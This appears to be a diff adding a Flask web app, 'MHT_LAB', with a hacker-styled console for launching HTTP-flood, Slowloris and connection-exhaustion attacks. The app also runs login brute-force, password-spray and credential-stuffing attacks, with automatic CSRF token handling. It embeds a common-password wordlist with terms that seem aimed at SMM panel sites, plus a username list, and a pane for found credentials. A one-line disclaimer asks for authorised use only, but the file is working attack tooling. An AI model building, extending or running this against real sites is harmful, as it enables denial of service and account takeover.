+    background-size:5px 5px,5px 5px;background-repeat:no-repeat}
+  textarea{resize:vertical;min-height:62px;font-size:12px}
+  .row{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+  .row3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:10px}
+  .chk{display:flex;align-items:center;gap:8px;font-size:11.5px;color:var(--dim);margin-top:14px}
+  .chk input{width:14px;height:14px;accent-color:var(--green);cursor:pointer}
+  .chk label{margin:0;text-transform:none;letter-spacing:0;font-size:11.5px;cursor:pointer}
+
+  button{font-family:inherit;font-size:12.5px;letter-spacing:.1em;text-transform:uppercase;
+         border-radius:2px;padding:11px 18px;cursor:pointer;transition:.14s;border:1px solid transparent}
+  .btn-run{background:var(--green);color:#03130b;width:100%;margin-top:18px;font-weight:700;
+           box-shadow:0 0 20px rgba(0,255,156,.28)}
+  .btn-run:hover{background:#5affc4;box-shadow:0 0 28px rgba(0,255,156,.5)}
+  .btn-run:disabled{background:#1b2a24;color:#3d5b4e;box-shadow:none;cursor:not-allowed}
+  .btn-stop{background:transparent;color:var(--red);border:1px solid rgba(255,51,85,.45);
+            width:100%;margin-top:8px}
+  .btn-stop:hover{background:rgba(255,51,85,.1);border-color:var(--red)}
+  .btn-stop:disabled{opacity:.3;cursor:not-allowed}
+  .btn-sm{background:var(--panel2);color:var(--dim);border:1px solid var(--line);padding:7px 11px;font-size:11px}
+  .btn-sm:hover{color:var(--green);border-color:var(--green2)}
+  .presets{display:grid;grid-template-columns:1fr 1fr;gap:7px}
+  .presets .btn-sm{text-transform:none;letter-spacing:.02em;text-align:left}
+  .hint{font-size:11px;color:var(--dim);margin-top:10px;line-height:1.6}
+  .hint::before{content:"> ";color:var(--green2)}
+
+  /* ---------- stats ---------- */
+  .stats{display:grid;grid-template-columns:repeat(4,1fr);gap:8px;margin-bottom:8px}
+  @media(max-width:760px){.stats{grid-template-columns:repeat(2,1fr)}}
+  .stat{background:var(--panel2);border:1px solid var(--line);border-radius:2px;padding:11px 12px;
+        position:relative;overflow:hidden}
+  .stat::after{content:"";position:absolute;left:0;top:0;bottom:0;width:2px;background:var(--line)}
+  .stat .k{font-size:9.5px;letter-spacing:.14em;text-transform:uppercase;color:var(--dim)}
+  .stat .v{font-size:21px;font-weight:700;margin-top:2px;font-variant-numeric:tabular-nums;
+           color:var(--txt);letter-spacing:-.02em}
+  .v.ok{color:var(--green);text-shadow:0 0 12px rgba(0,255,156,.35)}
+  .v.bad{color:var(--red);text-shadow:0 0 12px rgba(255,51,85,.3)}
+  .v.warn{color:var(--amber)}
+  .v small{font-size:11px;color:var(--dim);font-weight:400;margin-left:1px}
+  .stat:has(.v.ok)::after{background:var(--green)}
+  .stat:has(.v.bad)::after{background:var(--red)}
+  .stat:has(.v.warn)::after{background:var(--amber)}
+
+  canvas#chart{width:100%;height:118px;display:block;background:var(--panel2);
+               border:1px solid var(--line);border-radius:2px;margin-top:10px}
+  .codes{display:flex;flex-wrap:wrap;gap:6px;margin-top:10px}
+  .code{font-size:10.5px;padding:2px 8px;border-radius:2px;background:var(--panel2);
+        border:1px solid var(--line);color:var(--dim);letter-spacing:.04em}
+  .code b{color:var(--green);font-weight:700}
+
+  .log{background:#060a0d;border:1px solid var(--line);border-radius:2px;padding:10px 12px;
+       font-size:11.5px;height:118px;overflow-y:auto;color:var(--dim);line-height:1.75}
+  .log div::before{content:"> ";color:#2b4237}
+  .log .hit{color:var(--green);text-shadow:0 0 10px rgba(0,255,156,.4)}
+  .log::-webkit-scrollbar{width:5px}
+  .log::-webkit-scrollbar-thumb{background:var(--line);border-radius:2px}
+  .log::-webkit-scrollbar-track{background:transparent}
+
+  .notice{
+    border-left:2px solid var(--amber);background:#0a0c0a;
+    padding:10px 14px;font-size:11.5px;color:#c9a25a;margin:14px 0 18px;line-height:1.7;
+  }
+  footer{margin-top:34px;padding-top:14px;border-top:1px solid var(--line);
+         font-size:10.5px;letter-spacing:.1em;color:#2f463b;text-transform:uppercase;
+         display:flex;justify-content:space-between;flex-wrap:wrap;gap:8px}
+</style>
+</head>
+<body>
+<canvas id="rain"></canvas>
+<div class="grid"></div>
+<div class="scan"></div>
+<div class="vignette"></div>
+<div class="topline"></div>
+
+<div class="wrap">
+
+  <header>
+    <div>
+      <div class="logo"><svg class="mark" viewBox="0 0 64 64" aria-hidden="true"><defs><linearGradient id="hmark-g" x1="0.15" y1="0" x2="0.45" y2="1"><stop offset="0" stop-color="#c8fff0"/><stop offset=".3" stop-color="#00ff9c"/><stop offset="1" stop-color="#008a56"/></linearGradient><radialGradient id="hmark-bg" cx="50%" cy="30%" r="75%"><stop offset="0" stop-color="#1a5240"/><stop offset="1" stop-color="#071310"/></radialGradient></defs><rect width="64" height="64" rx="14" fill="url(#hmark-bg)"/><rect x="1" y="1" width="62" height="62" rx="13" fill="none" stroke="#00ff9c" stroke-width="1.6" stroke-opacity=".34"/><polygon points="13.5,48.5 13.5,11.5 22.6,11.5 32,29.6 41.4,11.5 50.5,11.5 50.5,48.5 42.4,48.5 42.4,26.6 32,54 21.6,26.6 21.6,48.5" fill="url(#hmark-g)"/></svg><span class="word">MHT<span class="brk">_</span>LAB<span class="blink">_</span></span></div>
+      <div class="sub">LOAD &amp; AUTH TESTING CONSOLE · PRIVATE TUNNEL</div>
+    </div>
+    <div class="hdr-right">
+      <div class="pill" id="stateTag"><span class="live" id="dot"></span><span id="stateTxt">idle</span></div>
+      <input id="token" placeholder="access token" autocomplete="off" spellcheck="false">
+    </div>
+  </header>
+
+  <div class="termbar">
+    <span class="p">root@mht</span><span>:~$</span>
+    <span>./lab --target</span><b id="targetShow">—</b><span class="caret">▌</span>
+    <span class="sp" id="uptimeShow"></span>
+  </div>
+
+  <div class="notice">
+    ကိုယ်ပိုင် server / ခွင့်ပြုချက်ရှိတဲ့ target ပေါ်မှာပဲ သုံးပါ။ Traffic က ဒီ machine ကနေ ထွက်တယ် — မင်း IP ပေါ်မှာ ကျမယ်။
+  </div>
+
+  <div class="tabs">
+    <div class="tab on" data-tab="ddos">[ ddos ]</div>
+    <div class="tab" data-tab="brute">[ brute ]</div>
+  </div>
+
+  <div class="grid2">
+    <!-- ---------- config ---------- -->
+    <div>
+      <div class="card" id="panel-ddos">
+        <h2>attack_vector</h2>
+
+        <label>Target URL</label>
+        <input id="url" placeholder="https://your-site.com/" value="" spellcheck="false">
+
+        <div class="row">
+          <div>
+            <label>Mode</label>
+            <select id="mode">
+              <option value="http">HTTP Flood (GET/POST)</option>
+              <option value="slowloris">Slowloris (half-open)</option>
+              <option value="conn">Connection Exhaustion</option>
+              <option value="mixed">Mixed (all three)</option>
+            </select>
+          </div>
+          <div>
+            <label>Method</label>
+            <select id="method">
+              <option>GET</option>
+              <option>POST</option>
+            </select>
+          </div>
+        </div>
+
+        <div class="row3">
+          <div><label>Threads</label><input id="threads" type="number" value="50" min="1" max="500"></div>
+          <div><label>Duration (s)</label><input id="duration" type="number" value="60" min="0"></div>
+          <div><label>Sockets/w</label><input id="sockets" type="number" value="10" min="1" max="200"></div>
+        </div>
+
+        <label>POST body (optional)</label>
+        <input id="body" placeholder="a=1&amp;b=2" spellcheck="false">
+
+        <div class="chk"><input type="checkbox" id="buster" checked><label for="buster">cache buster &nbsp;<code style="color:#2f463b">?_=random</code></label></div>
+
+        <button class="btn-run" id="runDdos">execute</button>
+        <button class="btn-stop" id="stopBtn" disabled>abort</button>
+        <div class="hint">Threads များလေ load များလေ။ ကိုယ့် bandwidth ကိုလည်း စားတယ်။</div>
+      </div>
+
+      <div class="card" id="panel-presets" style="margin-top:14px">
+        <h2>presets</h2>
+        <div class="presets">
+          <button class="btn-sm pset" data-t="10" data-d="10" data-m="http">baseline · 10×10s</button>
+          <button class="btn-sm pset" data-t="50" data-d="20" data-m="http">ramp · 50×20s</button>
+          <button class="btn-sm pset" data-t="8"  data-d="20" data-m="http">rate-limit probe</button>
+          <button class="btn-sm pset" data-t="5"  data-d="60" data-m="slowloris">slowloris · 5×60s</button>
+        </div>
+        <div class="hint">Preset နှိပ်ရင် thread / duration / mode ကို အလိုအလျောက် ဖြည့်ပေးတယ်။</div>
+      </div>
+
+      <div class="card" id="panel-brute" style="display:none">
+        <h2>auth_bruteforce</h2>
+
+        <label>Login URL (POST endpoint)</label>
+        <input id="burl" placeholder="https://your-site.com/" spellcheck="false">
+
+        <div class="row">
+          <div><label>User field</label><input id="ufield" value="username" spellcheck="false"></div>
+          <div><label>Pass field</label><input id="pfield" value="password" spellcheck="false"></div>
+        </div>
+
+        <div class="row">
+          <div>
+            <label>Strategy</label>
+            <select id="bfmode">
+              <option value="dictionary">Dictionary (user × pass)</option>
+              <option value="spray">Password Spray</option>
+              <option value="stuffing">Credential Stuffing</option>
+            </select>
+          </div>
+          <div><label>Delay (s)</label><input id="delay" type="number" value="0" step="0.1" min="0"></div>
+        </div>
+
+        <label>Usernames — တစ်ကြောင်းတစ်ယောက်</label>
+        <textarea id="users" placeholder="admin&#10;moehtetthar5" spellcheck="false"></textarea>
+
+        <label>Passwords — တစ်ကြောင်းတစ်ခု</label>
+        <textarea id="passes" placeholder="123456&#10;password&#10;admin" spellcheck="false"></textarea>
+
+        <div class="row">
+          <div><label>Threads</label><input id="bthreads" type="number" value="5" min="1" max="100"></div>
+          <div><label>Success marker</label><input id="marker" placeholder="Logout" spellcheck="false"></div>
+        </div>
+
+        <div class="chk"><input type="checkbox" id="csrf" checked><label for="csrf">auto CSRF token &nbsp;<span style="color:#2f463b">yii2 / laravel / django</span></label></div>
+
+        <div style="display:flex;gap:8px;margin-top:12px">
+          <button class="btn-sm" id="loadPass">load_wordlist</button>
+          <button class="btn-sm" id="loadUser">load_users</button>
+        </div>
+
+        <button class="btn-run" id="runBrute">execute</button>
+        <div class="hint">Marker ထည့်ရင် ပိုတိကျတယ် — login ပြီးရင် ပေါ်တဲ့ "Logout" စာသား။</div>
+      </div>
+    </div>
+
+    <!-- ---------- output ---------- -->
+    <div class="card">
+      <h2>live_output</h2>
+
+      <div class="stats">
+        <div class="stat"><div class="k">requests</div><div class="v" id="sTotal">0</div></div>
+        <div class="stat"><div class="k">rps</div><div class="v warn" id="sRps">0</div></div>
+        <div class="stat"><div class="k">ok</div><div class="v ok" id="sOk">0</div></div>
+        <div class="stat"><div class="k">errors</div><div class="v bad" id="sErr">0</div></div>
+      </div>
+
+      <div class="stats">
+        <div class="stat"><div class="k">p50</div><div class="v" id="sP50">0<small>ms</small></div></div>
+        <div class="stat"><div class="k">p95</div><div class="v" id="sP95">0<small>ms</small></div></div>
+        <div class="stat"><div class="k">timeouts</div><div class="v" id="sTo">0</div></div>
+        <div class="stat"><div class="k">attempts</div><div class="v" id="sAtt">0</div></div>
+      </div>
+
+      <canvas id="chart" width="900" height="220"></canvas>
+
+      <div class="codes" id="codes"></div>
+
+      <h2 style="margin-top:20px">event_stream</h2>
+      <div class="log" id="log"><div>awaiting command</div></div>
+
+      <h2 style="margin-top:20px">credentials_found</h2>
+      <div class="log" id="hits" style="height:76px"><div>—</div></div>
+    </div>
+  </div>
+
+  <footer>
+    <span>mht_lab · single file build</span>
+    <span>127.0.0.1:8080</span>
+  </footer>
+</div>
+
+<script>
+/* ---------------- matrix rain ---------------- */
+(function(){
+  const cv = document.getElementById('rain');
+  const cx = cv.getContext('2d');
+  let cols, drops, fs = 15;
+  const glyphs = 'アカサタナハマヤラワ0123456789ABCDEF<>/\\|=+*#$%&@'.split('');
+  function size(){
+    cv.width = window.innerWidth; cv.height = window.innerHeight;
+    cols = Math.floor(cv.width / fs);
+    drops = new Array(cols).fill(0).map(() => Math.random() * (cv.height / fs));
+  }
+  size();
+  window.addEventListener('resize', size);
+  let last = 0;
+  function tick(t){
+    if(t - last > 92){
+      last = t;
+      cx.fillStyle = 'rgba(5,7,10,.16)';
+      cx.fillRect(0,0,cv.width,cv.height);
+      cx.font = fs + 'px ui-monospace,Menlo,monospace';
+      for(let i=0;i<cols;i++){
+        const ch = glyphs[(Math.random()*glyphs.length)|0];
+        const x = i*fs, y = drops[i]*fs;
+        cx.fillStyle = Math.random() > .985 ? '#d8fff0' : '#00ff9c';
+        cx.fillText(ch, x, y);
+        if(y > cv.height && Math.random() > .975) drops[i] = 0;
+        drops[i]++;
+      }
+    }
+    requestAnimationFrame(tick);
+  }
+  requestAnimationFrame(tick);
+})();
+
+/* ---------------- app ---------------- */
+const $ = id => document.getElementById(id);
+let tab = 'ddos';
+
+$('token').value = localStorage.getItem('lab_token') || '';
+$('token').onchange = () => localStorage.setItem('lab_token', $('token').value.trim());
+
+function apiFetch(path, opts){
+  opts = opts || {};
+  const t = localStorage.getItem('lab_token');
+  if(t){
+    opts.headers = Object.assign({}, opts.headers, {'X-Lab-Token': t});
+  }
+  return fetch(path, opts);
+}
+
+document.querySelectorAll('.tab').forEach(t => t.onclick = () => {
+  document.querySelectorAll('.tab').forEach(x => x.classList.remove('on'));
+  t.classList.add('on');
+  tab = t.dataset.tab;
+  $('panel-ddos').style.display = tab === 'ddos' ? '' : 'none';
+  $('panel-brute').style.display = tab === 'brute' ? '' : 'none';
+  $('panel-presets').style.display = tab === 'ddos' ? '' : 'none';
+});
+
+async function post(path, data){
+  const r = await apiFetch(path, {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(data||{})});
+  return r.json();
+}
+
+$('runDdos').onclick = async () => {
+  const cfg = {
+    url: $('url').value.trim(),
+    mode: $('mode').value,
+    method: $('method').value,
+    threads: +$('threads').value,
+    duration: +$('duration').value,
+    sockets: +$('sockets').value,
+    body: $('body').value,
+    cache_buster: $('buster').checked,
+    verify_tls: false
+  };
+  if(!cfg.url) return alert('URL ထည့်ပါ');
+  const res = await post('/api/start', cfg);
+  if(!res.ok) alert(res.error);
+  else { $('stopBtn').disabled = false; }
+};
+
+$('runBrute').onclick = async () => {
+  const cfg = {
+    url: $('burl').value.trim(),
+    mode: 'brute',
+    bf_mode: $('bfmode').value,
+    user_field: $('ufield').value,
+    pass_field: $('pfield').value,
+    usernames: $('users').value,
+    passwords: $('passes').value,
+    threads: +$('bthreads').value,
+    delay: +$('delay').value,
+    success_marker: $('marker').value,
+    auto_csrf: $('csrf').checked,
+    verify_tls: false
+  };
+  if(!cfg.url) return alert('Login URL ထည့်ပါ');
+  if(!cfg.usernames.trim() || !cfg.passwords.trim()) return alert('username / password ထည့်ပါ');
+  const res = await post('/api/start', cfg);
+  if(!res.ok) alert(res.error);
+  else { $('stopBtn').disabled = false; }
+};
+
+$('stopBtn').onclick = async () => { await post('/api/stop', {}); $('stopBtn').disabled = true; };
+
+document.querySelectorAll('.pset').forEach(b => b.onclick = () => {
+  $('threads').value  = b.dataset.t;
+  $('duration').value = b.dataset.d;
+  $('mode').value     = b.dataset.m;
+  document.querySelectorAll('.pset').forEach(x => x.style.borderColor = '');
+  b.style.borderColor = 'var(--green)';
+  b.style.color = 'var(--green)';
+});
+
+$('loadPass').onclick = async () => {
+  const r = await apiFetch('/api/wordlist?name=passwords'); const j = await r.json();
+  if(j.ok) $('passes').value = j.lines.join('\n');
+};
+$('loadUser').onclick = async () => {
+  const r = await apiFetch('/api/wordlist?name=users'); const j = await r.json();
+  if(j.ok) $('users').value = j.lines.join('\n');
+};
+
+/* ---------------- chart ---------------- */
+const cv = $('chart'), ctx = cv.getContext('2d');
+function draw(samples){
+  const w = cv.width, h = cv.height;
+  ctx.clearRect(0,0,w,h);
+
+  ctx.strokeStyle = 'rgba(22,35,43,.9)'; ctx.lineWidth = 1;
+  for(let i=0;i<=4;i++){ const y=h*i/4; ctx.beginPath(); ctx.moveTo(0,y); ctx.lineTo(w,y); ctx.stroke(); }
+
+  if(!samples.length) return;
+  const max = Math.max(...samples, 1);
+
+  const pts = samples.map((v,i) => {
+    const x = i*(w/Math.max(samples.length-1,1));
+    const y = h - (v/max)*(h-14) - 7;
+    return [x,y];
+  });
+
+  // fill
+  ctx.beginPath();
+  pts.forEach(([x,y],i) => i ? ctx.lineTo(x,y) : ctx.moveTo(x,y));
+  ctx.lineTo(w,h); ctx.lineTo(0,h); ctx.closePath();
+  const g = ctx.createLinearGradient(0,0,0,h);
+  g.addColorStop(0,'rgba(0,255,156,.26)');
+  g.addColorStop(1,'rgba(0,255,156,0)');
+  ctx.fillStyle = g; ctx.fill();
+
+  // line
+  ctx.beginPath();
+  pts.forEach(([x,y],i) => i ? ctx.lineTo(x,y) : ctx.moveTo(x,y));
+  ctx.strokeStyle = '#00ff9c'; ctx.lineWidth = 2;
+  ctx.shadowColor = 'rgba(0,255,156,.75)'; ctx.shadowBlur = 9;
+  ctx.stroke();
+  ctx.shadowBlur = 0;
+
+  // head dot
+  const [hx,hy] = pts[pts.length-1];
+  ctx.beginPath(); ctx.arc(hx,hy,2.8,0,Math.PI*2);
+  ctx.fillStyle = '#d8fff0'; ctx.fill();
+}
+
+/* ---------------- poll ---------------- */
+async function poll(){
+  try{
+    const s = await (await apiFetch('/api/stats')).json();
+    $('sTotal').textContent = s.total;
+    $('sRps').textContent = s.rps;
+    $('sOk').textContent = s.ok;
+    $('sErr').textContent = s.err;
+    $('sP50').innerHTML = s.p50 + '<small>ms</small>';
+    $('sP95').innerHTML = s.p95 + '<small>ms</small>';
+    $('sTo').textContent = s.timeout;
+    $('sAtt').textContent = s.attempts;
+    $('dot').className = 'live' + (s.active ? ' on' : '');
+    $('stateTxt').textContent = s.active ? (s.mode + ' running') : 'idle';
+    $('targetShow').textContent = s.target || '—';
+    $('uptimeShow').textContent = s.active ? s.uptime + 's elapsed' : '';
+    if(s.active) $('stopBtn').disabled = false;
+
+    $('codes').innerHTML = Object.entries(s.codes).map(([k,v]) =>
+      `<div class="code">${k} <b>${v}</b></div>`).join('');
+
+    $('log').innerHTML = s.events.length
+      ? s.events.map(e => `<div>${e.t}  ${e.msg}</div>`).join('')
+      : '<div>awaiting command</div>';
+
+    $('hits').innerHTML = s.found.length
+      ? s.found.map(f => `<div class="hit">${f.user} : ${f.pass}</div>`).join('')
+      : '<div>—</div>';
+
+    draw(s.samples);
+  }catch(e){}
+}
+setInterval(poll, 700);
+poll();
+</script>
+</body>
+</html>"""
+
+
+WORDLISTS = {
+    "passwords": """123456
+password
+12345678
+qwerty
+123456789
+12345
+1234
+111111
+1234567
+dragon
+123123
+baseball
+abc123
+football
+monkey
+letmein
+shadow
+master
+666666
+qwertyuiop
+123321
+mustang
+1234567890
+michael
+654321
+superman
+1qaz2wsx
+7777777
+121212
+000000
+qazwsx
+123qwe
+killer
+trustno1
+jordan
+jennifer
+zxcvbnm
+asdfgh
+hunter
+buster
+soccer
+harley
+batman
+andrew
+tigger
+sunshine
+iloveyou
+2000
+charlie
+robert
+thomas
+hockey
+ranger
+daniel
+starwars
+klaster
+112233
+george
+computer
+michelle
+jessica
+pepper
+1111
+zxcvbn
+555555
+11111111
+131313
+freedom
+777777
+pass
+maggie
+159753
+aaaaaa
+ginger
+princess
+joshua
+cheese
+amanda
+summer
+love
+ashley
+nicole
+chelsea
+biteme
+matthew
+access
+yankees
+987654321
+dallas
+austin
+thunder
+taylor
+matrix
+admin
+admin123
+root
+toor
+test
+guest
+user
+demo
+panel
+perfectpanel
+smm
+socialfast""",
+    "users": """admin
+administrator
+root
+superadmin
+manager
+support
+test
+demo
+user
+guest
+moehtetthar5""",
+}
+
+
+@app.route("/")
+def index():
+    return Response(PAGE, mimetype="text/html")
+
+
+@app.route("/api/probe", methods=["POST"])
+def api_probe():
+    cfg = request.json or {}
+    url = _target(cfg)
+    t0 = time.time()
+    try:
+        r = requests.get(url, timeout=12, verify=False,
+                         headers={"User-Agent": random.choice(UA_POOL)},
+                         allow_redirects=False)
+        return jsonify({
+            "ok": True,
+            "status": r.status_code,
+            "latency": round((time.time() - t0) * 1000),
+            "server": r.headers.get("Server", "-"),
+            "len": len(r.content),
+            "headers": dict(list(r.headers.items())[:12]),
+        })
+    except Exception as e:
+        return jsonify({"ok": False, "error": str(e)})
+
+
+@app.route("/api/start", methods=["POST"])
+def api_start():
+    cfg = request.json or {}
+    mode = cfg.get("mode", "http")
+
+    if not cfg.get("url"):
+        return jsonify({"ok": False, "error": "target url required"}), 400
+
+    if mode == "brute":
+        users = [u.strip() for u in (cfg.get("usernames") or "").splitlines() if u.strip()]
+        pwds = [p.strip() for p in (cfg.get("passwords") or "").splitlines() if p.strip()]
+        if not users or not pwds:
+            return jsonify({"ok": False, "error": "need at least one username and one password"}), 400
+
+        bf_mode = cfg.get("bf_mode", "dictionary")
+        pairs = []
+        if bf_mode == "spray":
+            # one password across all users, repeat per password
+            for p in pwds:
+                for u in users:
+                    pairs.append((u, p))
+        elif bf_mode == "stuffing":
+            # pairwise zip
+            for u, p in zip(users, pwds):
+                pairs.append((u, p))
+        else:  # dictionary: every password for every user
+            for u in users:
+                for p in pwds:
+                    pairs.append((u, p))
+
+        import queue as _q
+        q = _q.Queue()
+        for pair in pairs:
+            q.put(pair)
+        cfg["_queue"] = q
+
+    ok, msg = RUNNER.start(mode, cfg)
+    if not ok:
+        return jsonify({"ok": False, "error": msg}), 409
+    return jsonify({"ok": True, "mode": mode})
+
+
+@app.route("/api/stop", methods=["POST"])
+def api_stop():
+    RUNNER.stop()
+    return jsonify({"ok": True})
+
+
+@app.route("/api/stats")
+def api_stats():
+    snap = RUNNER.stats.snapshot()
+    snap["active"] = RUNNER.is_active()
+    snap["mode"] = RUNNER.mode
+    snap["target"] = RUNNER.target
+    return jsonify(snap)
+
+
+@app.route("/api/wordlist", methods=["GET"])
+def api_wordlist():
+    name = request.args.get("name", "passwords")
+    blob = WORDLISTS.get(name)
+    if blob is None:
+        return jsonify({"ok": False, "error": "not found"}), 404
+    lines = [l.strip() for l in blob.splitlines() if l.strip()]
+    return jsonify({"ok": True, "lines": lines})
+
+
+if __name__ == "__main__":
+    PORT = int(os.environ.get("PORT", "8080"))
+    print("MHT Lab -> http://127.0.0.1:%d" % PORT)
+    app.run(host="127.0.0.1", port=PORT, threaded=True, debug=False)
